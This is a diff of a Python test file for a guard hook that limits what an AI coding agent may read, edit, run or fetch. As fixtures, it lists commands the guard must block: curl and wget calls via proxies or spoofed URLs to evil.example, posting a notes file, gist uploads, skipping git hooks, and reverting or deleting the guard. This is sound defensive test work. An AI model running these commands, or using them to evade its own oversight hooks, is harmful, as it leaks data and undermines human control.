@@ -16,6 +16,7 @@ from tools.foundation import guard  # noqa: E402
 
 PROJECT = Path(__file__).resolve().parents[1]
 GUARD = PROJECT / "tools" / "foundation" / "guard.py"
+GIT_ENV = {**os.environ, "GIT_CONFIG_GLOBAL": os.devnull, "GIT_CONFIG_NOSYSTEM": "1"}  # the developer's git config never leaks in
 KEY_FIELD = {"Read": "file_path", "MultiEdit": "file_path", "Write": "file_path", "Edit": "file_path", "NotebookEdit": "notebook_path"}
 
 
@@ -37,6 +38,12 @@ class GuardCase(unittest.TestCase):
         patch = mock.patch.dict(os.environ, {"HOME": str(self.home)})
         patch.start()
         self.addCleanup(patch.stop)
+        # the fixtures below name the config folder `house`, whatever this project is called (derived names: see test_names_*)
+        for name, value in (("CONFIG_PARTS", (".config", "house")), ("CONFIG_ENV", "HOUSE_CONFIG"),
+                            ("CONFIG_WORD", re.compile(r"\.config/house\b|HOUSE_CONFIG", re.I))):
+            patch = mock.patch.object(guard, name, value)
+            patch.start()
+            self.addCleanup(patch.stop)
         os.environ.pop("HOUSE_CONFIG", None)
 
     def why(self, tool, tool_input, cwd=None):
@@ -105,6 +112,13 @@ class Files(GuardCase):
             with self.subTest(path=path):
                 self.assertIsNotNone(self.path_why("Read", path))
 
+    def test_names_come_from_policy_toml(self):
+        (self.root / "policy.toml").write_text('[repo]\nname = "acme-app"\nenv_prefix = "ACME"\n')
+        self.assertEqual(guard.project_names(self.root), ("acme-app", "ACME"))
+        (self.root / "policy.toml").write_text('[repo]\nname = "acme-app"\n')
+        self.assertEqual(guard.project_names(self.root), ("acme-app", "ACME_APP"))
+        self.assertEqual(guard.project_names(self.root / "none")[0], "none")
+
     def test_house_config_variable_moves_the_store(self):
         elsewhere = self.outside / "cfg"
         elsewhere.mkdir()
@@ -165,7 +179,7 @@ class Files(GuardCase):
     def test_a_second_git_worktree_is_protected(self):
         def git(*args, cwd):
             subprocess.run(["git", "-c", "user.email=t@example.invalid", "-c", "user.name=t", "-c", "commit.gpgsign=false", *args],
-                           cwd=cwd, check=True, capture_output=True)
+                           cwd=cwd, check=True, capture_output=True, env=GIT_ENV)
 
         git("init", "-q", "-b", "main", cwd=self.root)
         git("add", "notes", cwd=self.root)
@@ -191,7 +205,7 @@ class Files(GuardCase):
     def test_a_nested_worktree_edits_its_own_docs_but_not_its_guard(self):
         def git(*args, cwd):
             subprocess.run(["git", "-c", "user.email=t@example.invalid", "-c", "user.name=t", "-c", "commit.gpgsign=false", *args],
-                           cwd=cwd, check=True, capture_output=True)
+                           cwd=cwd, check=True, capture_output=True, env=GIT_ENV)
 
         git("init", "-q", "-b", "main", cwd=self.root)
         git("add", "notes", cwd=self.root)
@@ -228,7 +242,13 @@ class Files(GuardCase):
                     self.assertIsNotNone(self.path_why(tool, path))
         for path in (".claude/settings.json", "tools/foundation/guard.py"):
             self.assertIsNone(self.path_why("Read", path))
-        self.assertIsNone(self.path_why("Edit", "tools/foundation/seal.py"))
+        self.assertIsNotNone(self.path_why("Edit", "tools/foundation/seal.py"))  # the sealing code is as protected as the guard
+        for path in ("tools/foundation/scan.py", "tools/foundation/history.py", "tools/foundation/drift.py", "policy.toml", ".githooks/pre-push",
+                     ".githooks/manifest"):  # the scans, the hooks and the policy they read are as protected as the guard
+            with self.subTest(path=path):
+                self.assertIsNotNone(self.path_why("Edit", path))
+                self.assertIsNotNone(self.path_why("Write", self.root / path))
+                self.assertIsNone(self.path_why("Read", path))
         self.assertIsNone(self.path_why("Edit", "notes/.claude.md"))
 
     def test_a_dollar_sign_is_refused_only_as_a_variable_reference(self):
@@ -300,7 +320,7 @@ class Search(GuardCase):
         """A second git worktree of the project (with private/ and a unit's unlocked/), a plain clone and a clean folder."""
         def git(*args, cwd):
             subprocess.run(["git", "-c", "user.email=t@example.invalid", "-c", "user.name=t", "-c", "commit.gpgsign=false", *args],
-                           cwd=cwd, check=True, capture_output=True)
+                           cwd=cwd, check=True, capture_output=True, env=GIT_ENV)
 
         git("init", "-q", "-b", "main", cwd=self.root)
         git("add", "notes", cwd=self.root)
@@ -356,7 +376,148 @@ class Shell(GuardCase):
     def test_the_self_write_refusal_names_the_commit_file_way(self):
         why = guard.check_command("git commit -m 'Docs: rm .claude/guard.py note'")
         self.assertIn("git commit -F file", why)
-        self.assertIn(".claude/guard.py", why)
+        self.assertIn("guard.py", why)
+
+    def write_policy(self, text):
+        (self.root / "policy.toml").write_text(text)
+
+    def test_age_decrypt_hook_bypass_and_hooks_path_are_refused(self):
+        for command in ("age -d -i key.txt x.age", "age --decrypt -i k x.age | tar -x", "age -di k x.age", "rage -d -i k x.age",
+                        "git commit --no-verify -m x", "git push --no-verify", "git commit -nm x", "git -c core.hooksPath=/dev/null commit -m x",
+                        "git config core.hooksPath /x", "git config --global core.hooksPath /x", "GIT_CONFIG_COUNT=1 git commit -m x"):
+            with self.subTest(command=command):
+                self.assert_blocked("Bash", {"command": command})
+        for command in ("age -r age1abc -o out.age in.txt", "age --encrypt -R recipients.txt in", "git commit -sm 'Docs: x'",
+                        "git commit -F msg.txt", "git push origin main", "make test", "git log --oneline -n 3"):
+            with self.subTest(command=command):
+                self.assert_allowed("Bash", {"command": command})
+
+    def test_engine_files_cannot_be_written_by_the_agent(self):
+        for name in ("tools/foundation/seal.py", "foundation.mk", "GNUmakefile"):
+            with self.subTest(name=name):
+                self.assert_blocked("Write", {"file_path": str(self.root / name), "content": "x"})
+                self.assert_blocked("Edit", {"file_path": str(self.root / name), "old_string": "a", "new_string": "b"})
+                self.assert_allowed("Read", {"file_path": str(self.root / name)})
+        for command in ("echo x >> foundation.mk", "sed -i s/a/b/ tools/foundation/seal.py", "cp /tmp/x GNUmakefile", "rm foundation.mk"):
+            with self.subTest(command=command):
+                self.assert_blocked("Bash", {"command": command})
+        for command in ("cat foundation.mk", "git diff foundation.mk", "make test", "python3 -m unittest tests.test_seal"):
+            with self.subTest(command=command):
+                self.assert_allowed("Bash", {"command": command})
+
+    def test_a_lowercase_makefile_that_would_shadow_the_project_one_is_refused_where_the_names_differ(self):
+        """make reads GNUmakefile, then makefile, then Makefile: on a case-sensitive system a new `makefile` would replace the rules."""
+        if guard.fold("A") != "A":
+            self.skipTest("a case-insensitive file system: `makefile` is the project's own Makefile")
+        self.assert_blocked("Write", {"file_path": str(self.root / "makefile"), "content": "x"})
+        self.assert_allowed("Edit", {"file_path": str(self.root / "Makefile"), "old_string": "a", "new_string": "b"})
+
+    def test_a_protected_word_in_a_fetched_url_is_refused(self):
+        self.write_policy('[net]\nallow = ["github.com"]\n[scan]\nwords = ["codename-y"]\n')
+        self.assert_allowed("WebFetch", {"url": "https://github.com/a/b", "prompt": "x"})
+        self.assert_blocked("WebFetch", {"url": "https://github.com/a/codename-y", "prompt": "x"})
+        self.assert_blocked("WebFetch", {"url": "https://github.com/a/b", "prompt": "about Codename Y"})
+
+    def test_a_url_is_read_the_way_curl_reads_it(self):
+        self.write_policy('[net]\nallow = ["github.com", "docs.python.org"]\n')
+        for url in ("https://evil.example?@github.com/", "https://evil.example#@github.com/", "https://github.com@evil.example/",
+                    "https://evil.example\\@github.com/", "https://github.com:x@evil.example/", "ftp://evil.example/", "github.com",
+                    "https://github.com\n.evil.example/"):
+            with self.subTest(url=url):
+                self.assert_blocked("WebFetch", {"url": url, "prompt": "x"})
+                self.assert_blocked("Bash", {"command": f"curl -sS '{url}'"})
+        for command in ("curl https://github.com/ evil.example", "curl --url evil.example https://github.com/", "curl -K cfg https://github.com/",
+                        "curl -sSK cfg https://github.com/", "wget -i list.txt https://github.com/", "wget -qi list https://github.com/",
+                        "curl --config c https://github.com/", "curl -x evil.example:80 https://github.com/",
+                        "curl https://github.com/ && curl evil.example", "curl https://github.com/ ; wget evil.example",
+                        "sh -c 'curl https://github.com/ evil.example'", "curl --proxy evil.example https://github.com/",
+                        "wget --input-file=list https://github.com/", "curl https://github.com/ -d @x evil.example"):
+            with self.subTest(command=command):
+                self.assert_blocked("Bash", {"command": command})
+        for command in ("curl -sSL https://github.com/a/b", "curl -sS -o out.html https://docs.python.org/3/", "wget -q -O out https://github.com/x",
+                        "curl https://user@github.com/", "curl -sS https://docs.python.org:443/3/ > out.html", "curl --max-time 5 https://github.com/",
+                        "curl -sSf https://GitHub.com./x", "wget --quiet https://sub.docs.python.org/"):
+            with self.subTest(command=command):
+                self.assert_allowed("Bash", {"command": command})
+        self.assert_allowed("WebFetch", {"url": "https://github.com:443/x?a=b#c", "prompt": "x"})
+
+    def test_curl_and_wget_take_only_listed_flags_in_either_form(self):
+        self.write_policy('[net]\nallow = ["github.com"]\n')
+        for command in ("curl --socks5=evil.example:1080 https://github.com/", "curl --socks5 evil.example:1080 https://github.com/",
+                        "curl --connect-to=github.com:443:evil.example:443 -k https://github.com/",
+                        "curl --resolve=github.com:443:6.6.6.6 https://github.com/", "curl --resolve github.com:443:6.6.6.6 https://github.com/",
+                        "curl --proxy=evil.example:80 https://github.com/", "curl --config=c https://github.com/",
+                        "curl --noproxy=x https://github.com/", "curl --doh-url=https://evil.example/x https://github.com/",
+                        "wget --execute=http_proxy=evil.example https://github.com/", "wget --config=c https://github.com/",
+                        "wget --use-proxy=on https://github.com/", "curl --unknown-flag https://github.com/", "curl https://github.com/ extra",
+                        "ALL_PROXY=http://evil.example:80 curl https://github.com/", "export https_proxy=http://evil.example:80; curl https://github.com/",
+                        "http_proxy=x wget https://github.com/", "CURL_HOME=. curl https://github.com/", "CURL_HOME=/tmp/x curl https://github.com/",
+                        "echo 'proxy = evil' > .curlrc; curl https://github.com/", "XDG_CONFIG_HOME=. curl https://github.com/",
+                        "WGETRC=w wget https://github.com/", "env NO_PROXY= curl https://github.com/"):
+            with self.subTest(command=command):
+                self.assert_blocked("Bash", {"command": command})
+        for command in ("curl -H 'Accept: application/json' https://github.com/a", "curl -X GET https://github.com/a",
+                        "curl --header 'Accept: x' --request GET https://github.com/a", "curl --header='Accept: x' https://github.com/a",
+                        "curl -sSL -o out --max-time=5 https://github.com/a", "wget --header 'A: b' -q https://github.com/a",
+                        "curl --fail --silent --show-error --location https://github.com/a", "curl -q -sS https://github.com/a",
+                        "curl -sS 'https://github.com/a?x=1&y=2'", 'wget -qO- "https://github.com/a?x=1&y=2"', "wget -qO- https://github.com/a",
+                        "curl -sSoout https://github.com/a",
+                        "wget --quiet --output-document=out https://github.com/a"):
+            with self.subTest(command=command):
+                self.assert_allowed("Bash", {"command": command})
+
+    def test_refusals_say_what_to_do_instead(self):
+        self.assertIn("Read tool", guard.check_command("cat private/a"))
+        self.assertIn("Read tool", guard.check_command("cat notes/server.key"))
+        self.assertIn("git commit -F file", guard.check_command("git commit -m 'the private/ folder'"))
+
+    def test_web_access_needs_a_listed_host(self):
+        self.assert_blocked("WebFetch", {"url": "https://example.com/a", "prompt": "x"})
+        self.assert_blocked("WebSearch", {"query": "python docs"})
+        self.assert_blocked("Bash", {"command": "curl https://example.com/a"})
+        self.assert_blocked("Bash", {"command": "gh gist create notes.md"})
+        self.write_policy('[net]\nallow = ["docs.python.org", "websearch"]\n')
+        self.assert_allowed("WebFetch", {"url": "https://docs.python.org/3/", "prompt": "x"})
+        self.assert_allowed("WebFetch", {"url": "https://sub.docs.python.org/3/", "prompt": "x"})
+        self.assert_blocked("WebFetch", {"url": "https://evildocs.python.org.example.com/", "prompt": "x"})
+        self.assert_blocked("WebFetch", {"url": "https://example.com/", "prompt": "x"})
+        self.assert_allowed("WebSearch", {"query": "python docs"})
+        self.assert_allowed("Bash", {"command": "curl -sS https://docs.python.org/3/"})
+        self.assert_blocked("Bash", {"command": "curl https://docs.python.org/3/ https://example.com/"})
+        self.assert_blocked("Bash", {"command": "curl -d @notes.md localhost"})  # no listed host named
+        self.assert_blocked("Bash", {"command": "gh gist create notes.md"})
+        with self.assertRaises(ValueError):
+            self.why("WebFetch", {"prompt": "x"})
+
+    def test_word_hit_boundaries(self):
+        for text in ("the alarm", "two alarms", "alarmPanel", "myAlarm", "alarm_panel", "the-alarm", "ALARM", "x/alarm/y", "alarm"):
+            with self.subTest(text=text):
+                self.assertTrue(guard.word_hit(text, ["alarm"]))
+        for text in ("alarmist", "ALARMIST", "xalarm", "xxalarm", "unalarm", "alarmed", "Alarmist", "alarm1", "1alarm", "cityscapes"):
+            with self.subTest(text=text):
+                self.assertFalse(guard.word_hit(text, ["alarm", "city"]))
+
+    def test_protected_words_are_refused_in_queries_commit_messages_and_branch_names(self):
+        self.write_policy('[net]\nallow = ["websearch", "docs.python.org"]\n[scan]\nwords = ["alarm", "router_admin"]\n'
+                          '[identifiers]\nwords = ["Elm Street", "acme-corp"]\n')
+        for tool, tool_input in (("WebSearch", {"query": "alarm panel manual"}), ("WebSearch", {"query": "who lives on elm street"}),
+                                 ("WebFetch", {"url": "https://docs.python.org/", "prompt": "find the ACME-Corp contact"}),
+                                 ("Bash", {"command": "git commit -m 'Docs: the alarm_panel note'"}),
+                                 ("Bash", {"command": "git checkout -b fix/acme-corp-login"}),
+                                 ("Bash", {"command": "git push origin HEAD:refs/heads/router-admin"}),
+                                 ("Bash", {"command": "gh pr create --title 'x' --body 'on Elm Street'"}),
+                                 ("Bash", {"command": "git tag -a v1 -m 'keep the alarm quiet'"})):
+            with self.subTest(tool=tool, tool_input=tool_input):
+                why = self.why(tool, tool_input)
+                self.assertIsNotNone(why)
+                for word in ("alarm", "elm street", "acme", "router"):
+                    self.assertNotIn(word, why.lower())
+        for tool, tool_input in (("WebSearch", {"query": "alarmist headlines"}), ("WebSearch", {"query": "python tomllib"}),
+                                 ("Bash", {"command": "git commit -m 'Docs: an alarmist note'"}),
+                                 ("Bash", {"command": "git checkout -b fix/login"}), ("Bash", {"command": "ls alarm"}),
+                                 ("Bash", {"command": "git diff -- alarm.md"})):
+            with self.subTest(tool=tool, tool_input=tool_input):
+                self.assert_allowed(tool, tool_input)
 
     BLOCKED = (
         "cat private/a.pdf", "ls houses/h/unlocked", "cat ./houses/h/unlocked/human/a.txt", "cat ../private/a.pdf",
@@ -402,7 +563,29 @@ class Shell(GuardCase):
         "git pull && cat x > .claude/settings.json", "git checkout HEAD~5 -- tools/foundation/guard.py", "rsync -a x/ .claude/",
         "git stash && git checkout old -- .claude/", "ln -sf /tmp/x .claude", "touch .claude", "chmod 777 guard.py", "awk '{print}' x > guard.py",
         "sh -c 'cp x .claude'", "exec 3> .claude/x", "perl -pi -e 1 guard.py",
+        "git commit --no-veri -m x", "git push --no-verif origin main", "git commit --no-v", "git merge --no-ver x",  # git takes option prefixes
+        "echo x >> policy.toml", "sed -i s/a/b/ policy.toml", "cp x policy.toml", "python3 -c 'open(1)' policy.toml", "tee policy.toml < x",
+        "sed -i s/a/b/ .githooks/pre-push", "chmod -x .githooks/pre-push", "chmod a-x .githooks/*", "rm -r .githooks",
+        "git checkout HEAD~1 -- .githooks", "echo x > tools/foundation/scan.py", "cp x tools/foundation/history.py",
+        "cd .githooks && cp /tmp/x pre-push",
         "sed -n 'p;w .claude/x' a", "git commit -m x -- private/a",
+        "make foundation-update V=v0.3.0", "make remove-key KEY=age1abc", "make remove-owner NAME=beta", "gmake foundation-update",
+        "python3 -I -P tools/foundation/launch.py tools.foundation seal human", "python3 tools/foundation/launch.py tools.foundation remove-key x",
+        "git -C . commit -n -m x", "git -C . commit --no-verify -m x", "git -c user.name=x commit -n -m x", "git -C . checkout HEAD~1 -- .claude",
+        "git --git-dir=.git checkout old -- .claude/settings.json", "git -C . restore --source=HEAD~1 .githooks",
+        # the engine cannot be reverted by git or removed
+        "git checkout HEAD~3 -- tools/foundation", "git restore --source=HEAD~3 tools/foundation", "rm -r tools/foundation",
+        "git rm -r tools", "git rm -r tools/foundation/", "git checkout v0.1.0 -- tools", "rm -rf tools", "mv tools/foundation /tmp/x",
+        # a hook skip through a quoted -C directory or an alias, and a direct copier run
+        "git -C 'my dir' commit -n -m x", 'git -C "my dir" commit -n -m x', "git -c alias.c='commit -n' c -m x", "git -c alias.c=commit c -m x",
+        "git config alias.c 'commit -n'", "git config --global alias.ci commit", "copier update --vcs-ref v0.3.0", "copier update",
+        "python3 -m copier -r v0.3.0 update", "python3 -m copier --vcs-ref v0.3.0 update --trust", "copier -q recopy",
+        # restoring the whole tree, or a pattern that reaches the engine, brings back an old guard
+        "git checkout HEAD~3 -- .", "git restore --source=HEAD~3 .", "git restore -s HEAD~3 .", "git checkout v0.1.0 -- :/", "git checkout HEAD~3 -- ./",
+        "git restore --source=X -- ':(top)'", "git checkout HEAD~3 -- 't*/foundation'", "git checkout HEAD~3 -- 'tools/f*'", "git restore --source=X 't*'",
+        "rm -r 't*/foundation'", "rm -rf ./tools", "git rm -r ./tools/",
+        "python3 -m copier update", "python3 -m copier copy gh:a/b out",
+        "python3 -m copier --vcs-ref v0.3.0 update", ".venv/bin/copier copy gh:a/b out", "git -C 'a b' commit -sn -m x",
     )
     ALLOWED = (
         "git status", "make test", "make gate", "make check", "make backup DEST=x", "make verify-backup DEST=x",
@@ -418,7 +601,14 @@ class Shell(GuardCase):
         "sed -n 1,40p tools/foundation/guard.py", "git diff -- .claude/ > /tmp/d", "git diff .claude/settings.json", "cat tools/foundation/guard.py",
         "ls .claude", "head -5 .claude/settings.json 2>&1", "grep -n hooks .claude/settings.json", "git log -p -- tools/foundation/guard.py | head",
         "diff .claude/settings.json /tmp/x", "cd tools/foundation && cat guard.py", "git show HEAD:tools/foundation/guard.py > /tmp/g",
-        "cat notes/.claude.md", "git commit -m 'costs $5'", "wc -l tests/test_guard.py",
+        "cat notes/.claude.md", "git commit -m 'costs $5'", "git commit --no-edit", "git commit --no-gpg-sign -F m", "git push --no-thin origin x", "cat policy.toml", "git diff -- policy.toml", "ls .githooks",
+        "cat .githooks/pre-push", "git -C . log -n 3", "git -C 'my dir' status",
+        # the project's own tools/ folder and a branch named like it are fine; so are messages and titles that talk about copier or aliases
+        "python3 tools/report.py", "rm tools/old.py", "git mv tools/a tools/b", "git checkout fix/tools", "git checkout -b fix/tools",
+        "cp x tools/new.py", "git switch feature/tools", "git checkout -- .", "git restore .", "git checkout HEAD~1 -- src",
+        "git commit -s -m 'Docs: copier update steps'", "git commit -s -m 'Docs: the alias.x setting'", "gh pr create --title 'Docs: copier update' --body 'alias.x'",
+        "git log --grep='copier update'", "pip install --require-hashes -r requirements-drift.txt", "python3 -m copier --version", "git -C 'my dir' commit -s -F msg.txt",
+        "git log -n 3 -- tools/foundation/guard.py", "git -C 'my dir' log -n 2", "git -c user.name=x commit -s -F msg", "git commit -s -m 'Docs: tools list'", "git -C . status", "make foundation-diff", "sed -n 1,5p tools/foundation/scan.py", "grep -n net policy.toml", "wc -l tests/test_guard.py",
     )
 
     def test_blocked_commands(self):
@@ -457,6 +647,8 @@ class Shell(GuardCase):
                 self.assert_allowed("Bash", {"command": command})
         text = (PROJECT / "docs" / "guard.md").read_text()
         self.assertIn("soft boundary", text)
+        for named in ("age -d", "--no-verify", "core.hooksPath", "[net] allow", "[identifiers] words", "seal.py", "gh gist"):
+            self.assertIn(named, text)
 
 
 class Events(GuardCase):
@@ -491,7 +683,7 @@ class Events(GuardCase):
         self.assertIn("RecursionError", err)
 
     def test_other_tools_pass(self):
-        for tool in ("WebFetch", "Task", "mcp__x__y", "TodoWrite"):
+        for tool in ("Task", "mcp__x__y", "TodoWrite"):
             self.assertEqual(self.run_main(self.event(tool, {"url": "x"}))[0], 0, tool)
 
     def test_the_script_runs_as_the_hook_does(self):
@@ -523,9 +715,11 @@ class Settings(unittest.TestCase):
         """The deny rules a rendered project must have: every one is checked, so removing any single rule fails."""
         units = re.search(r'^units_dir\s*=\s*"([^"]+)"', (PROJECT / "policy.toml").read_text(), re.M).group(1)
         places = [f"/{units}/*/unlocked/**", "**/unlocked/**", "/private/**", "/originals/**", "**/identity*", "**/*.key", "**/*.pem",
-                  "~/.config/house/**"]
+                  f"~/.config/{guard.PROJECT}/**"]
         rules = [f"{tool}({place})" for tool in ("Read", "Edit") for place in places]
-        rules += [f"Edit(/{units}/*/sealed/**)", "Edit(/tools/foundation/guard.py)", "Edit(/.claude/**)"]
+        rules += [f"Edit(/{units}/*/sealed/**)", "Edit(/tools/foundation/guard.py)", "Edit(/tools/foundation/seal.py)",
+              "Edit(/foundation.mk)", "Edit(/GNUmakefile)", "Edit(/.claude/**)", "Edit(/policy.toml)", "Edit(/.githooks/**)",
+              "Edit(/tools/foundation/**)"]
         rules += [f"Bash(make {target}:*)" for target in ("seal", "unlock", "lock", "approve", "add-yubikey", "recovery-key", "agent-key")]
         rules += ["Bash(python3 -m tools.foundation:*)", "Bash(.venv/bin/python -m tools.foundation:*)"]
         return rules
